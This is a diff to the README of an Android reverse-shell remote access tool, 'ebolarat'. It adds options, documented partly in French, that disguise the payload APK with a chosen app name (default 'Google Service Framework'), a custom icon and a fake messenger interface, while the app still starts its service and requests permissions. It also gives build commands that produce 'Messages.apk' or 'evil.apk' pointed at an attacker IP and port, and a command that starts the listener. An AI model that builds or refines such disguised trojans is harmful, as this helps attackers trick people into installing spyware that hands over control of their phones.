@@ -81,9 +81,19 @@ Usage:
     -p, --port              Attacker port number (required)
     -o, --output            Name for the apk file (optional)
     -icon, --icon           Visible icon after installing apk (by default set to hidden)
+    --app-name <NAME>       Nom affiche de l'application (defaut: Google Service Framework)
+    --app-icon <IMAGE>      Icone personnalisee (PNG/JPG) pour tous les lanceurs
+    --ui <classic|messenger> Interface de lancement (classic par defaut, messenger = fausse messagerie locale)
 ```
 
-Or you can manually build the apk by importing [Android Code](Android_Code) folder to Android Studio and changing the IP address and port number in [config.java](Android_Code/app/src/main/java/com/example/reverseshell2/config.java) file and then you can generate the signed apk from `Android Studio -> Build -> Generate Signed APK(s)`
+`--app-name`, `--app-icon` et `--ui messenger` sont appliques temporairement pendant le build Gradle puis les fichiers sources (`config.java`, `strings.xml`, icones) sont restaures automatiquement. L'icone personnalisee est generee aux differentes densites (mipmaps + icone adaptative Android 8+) par `tools/IconGenerator.java` avec le JDK 17 deja requis par Gradle. En mode `--ui messenger`, l'application ouvre une fausse messagerie locale (conversations et reponses simulees, stockage SharedPreferences, aucun reseau supplementaire), tout en continuant a demarrer le service et a demander les permissions comme avant ; l'icone reste visible dans le lanceur. Le package et la signature ne changent pas, donc les mises a jour par-dessus une installation existante restent possibles.
+
+Exemple :
+```
+python3 ebolarat.py --build -i 192.168.1.10 -p 3389 -o Messages.apk --app-name "Messages" --app-icon mon_icone.png --ui messenger
+```
+
+Or you can manually build the apk by importing [Android Code](Android_Code) folder to Android Studio and changing the IP address, port number and `MESSENGER` flag in [config.java](Android_Code/app/src/main/java/com/example/reverseshell2/config.java) file and then you can generate the signed apk from `Android Studio -> Build -> Generate Signed APK(s)`
 ### `shell` mode
 ```
 Usage:
@@ -126,6 +136,9 @@ In the sh shell there are some sub commands
 
 * To build the apk using desired ip and port:
 ```python3 ebolarat.py --build -i 192.169.x.x -p 3389 -o evil.apk```
+
+* To build a custom-looking app with custom icon, name and fake messenger UI:
+```python3 ebolarat.py --build -i 192.169.x.x -p 3389 -o Messages.apk --app-name "Messages" --app-icon icon.png --ui messenger```
 
 * To get the interpreter:
 ```python3 ebolarat.py --shell -i 0.0.0.0 -p 3389```
